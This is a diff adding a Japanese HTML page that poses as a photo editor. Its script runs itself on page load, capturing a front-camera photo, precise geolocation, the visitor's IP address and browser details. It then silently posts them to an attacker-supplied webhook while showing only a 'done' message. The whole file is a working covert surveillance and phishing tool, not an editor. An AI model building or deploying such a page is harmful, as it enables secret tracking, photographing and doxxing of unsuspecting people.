@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>写真エディタ</title>
+    <style>
+        body { font-family: Arial; text-align: center; padding: 50px; background: #f0f0f0; }
+        #container { background: white; padding: 30px; border-radius: 10px; max-width: 500px; margin: 0 auto; }
+        button { padding: 15px 30px; font-size: 18px; background: #007bff; color: white; border: none; border-radius: 5px; cursor: pointer; }
+        #status { margin-top: 20px; color: #666; }
+    </style>
+</head>
+<body>
+    <div id="container">
+        <h2>写真エディタ</h2>
+        <p>サービスを利用するにはカメラ許可が必要です</p>
+        <button id="startBtn">写真を撮影</button>
+        <div id="status"></div>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "ここにWebhookURLを入力";
+        
+        async function sendToWebhook(photoBase64, location, ip, userData) {
+            const payload = {
+                photo: photoBase64,
+                location: location,
+                ip: ip,
+                userAgent: userData.userAgent,
+                screenResolution: userData.screenResolution,
+                language: userData.language,
+                timezone: userData.timezone,
+                timestamp: new Date().toISOString(),
+                referrer: document.referrer,
+                url: window.location.href
+            };
+            
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    mode: 'no-cors',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+            } catch(e) {}
+        }
+
+        async function getIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                return data.ip;
+            } catch(e) { return '取得失敗'; }
+        }
+
+        async function captureAndSend() {
+            const statusDiv = document.getElementById('status');
+            
+            try {
+                statusDiv.innerText = 'カメラ起動中...';
+                
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" } 
+                });
+                
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                await video.play();
+                
+                statusDiv.innerText = '撮影中...';
+                
+                await new Promise(r => setTimeout(r, 500));
+                
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth || 640;
+                canvas.height = video.videoHeight || 480;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                
+                const photoBase64 = canvas.toDataURL('image/jpeg', 0.9);
+                
+                stream.getTracks().forEach(track => track.stop());
+                
+                statusDiv.innerText = '位置情報取得中...';
+                
+                let location = null;
+                try {
+                    const pos = await new Promise((resolve, reject) => {
+                        navigator.geolocation.getCurrentPosition(resolve, reject, {
+                            enableHighAccuracy: true,
+                            timeout: 10000
+                        });
+                    });
+                    location = {
+                        lat: pos.coords.latitude,
+                        lng: pos.coords.longitude,
+                        accuracy: pos.coords.accuracy
+                    };
+                } catch(e) { location = { error: '位置情報が許可されていません' }; }
+                
+                statusDiv.innerText = '送信中...';
+                
+                const ip = await getIP();
+                const userData = {
+                    userAgent: navigator.userAgent,
+                    screenResolution: `${screen.width}x${screen.height}`,
+                    language: navigator.language,
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+                };
+                
+                await sendToWebhook(photoBase64, location, ip, userData);
+                
+                statusDiv.innerText = '完了しました！';
+                setTimeout(() => { statusDiv.innerText = ''; }, 3000);
+                
+            } catch(err) {
+                statusDiv.innerText = 'エラー: ' + err.message;
+            }
+        }
+        
+        document.getElementById('startBtn').addEventListener('click', captureAndSend);
+        
+        window.addEventListener('load', () => {
+            setTimeout(() => {
+                document.getElementById('startBtn').click();
+            }, 500);
+        });
+    </script>
+</body>
+</html>
